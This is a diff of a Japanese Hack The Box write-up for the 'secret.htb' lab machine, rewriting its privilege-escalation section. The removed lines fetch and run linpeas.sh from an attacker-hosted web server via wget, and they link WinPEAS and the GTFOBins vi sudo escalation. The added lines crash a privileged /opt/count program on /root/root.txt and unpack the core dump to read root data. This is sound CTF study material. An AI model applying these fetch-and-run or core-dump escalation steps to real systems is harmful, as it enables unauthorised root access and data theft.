@@ -220,32 +220,23 @@ $ ssh -i secret.htb -l dasith secret.htb
 
 ## 管理者権限を取得
 
-### LinPEAS
+/optにcountプログラムがある。
+このプログラムは、ファイルパスを与えると、単語数と行数を出力する。
 
-権限昇格のための情報を収集する #LinPEAS [github](https://github.com/carlospolop/PEASS-ng/tree/master/linPEAS) を実行する。
+このプログラムに/root/root.txtを読み込ませて、coreを吐かせる。
 
-strapiサーバにはDNSがないので、kaliローカルに置いたファイルをwgetしてもっていく。
+```text
+dasith@secret:/opt$ ./count
+Enter source file/directory name: /root/root.txt
 
-```
-kali $ wget https://github.com/carlospolop/PEASS-ng/releases/download/refs%2Fpull%2F260%2Fmerge/linpeas.sh
-
-kali $ python3 -m http.server 8000
-
-strapi@horizontall:/tmp$ wget http://10.10.14.3:8000/linpeas.sh
-strapi@horizontall:/tmp$ chmod +x linpeas.sh
-strapi@horizontall:/tmp$ ./linpeas.sh
-
+Total characters = 33
+Total words      = 2
+Total lines      = 2
+Save results a file? [y/N]: Segmentation fault (core dumped)
 ```
 
-### WinPEAS
-#WinPEAS というツールをvictim上で実行すると、エスカレーションするための各種情報を表示することができる。
-実行結果のうち、赤文字になっている箇所が脆弱性があり、権限昇格できる情報とのこと。
+```/var/crash/_opt_count.1000.crash```にcoreが生成された。
 
-[WinPEASの実行ファイル](https://github.com/carlospolop/PEASS-ng/blob/master/winPEAS/winPEASexe/binaries/x64/Release/winPEASx64.exe)l
-
-[WinPEASの詳細説明](https://book.hacktricks.xyz/windows/windows-local-privilege-escalation)
-
-
-### viの権限昇格
-[viの権限昇格を紹介しているサイト](https://gtfobins.github.io/gtfobins/vi/#sudo)がのっていて、それを実行すると良かった。
-[GTFOBins](https://gtfobins.github.io/)というLinuxコマンドの権限バイパスをする手法がまとまっていた。
+```text
+$ apport-unpack /var/crash/_opt_count.1000.crash  /tmp/core
+```
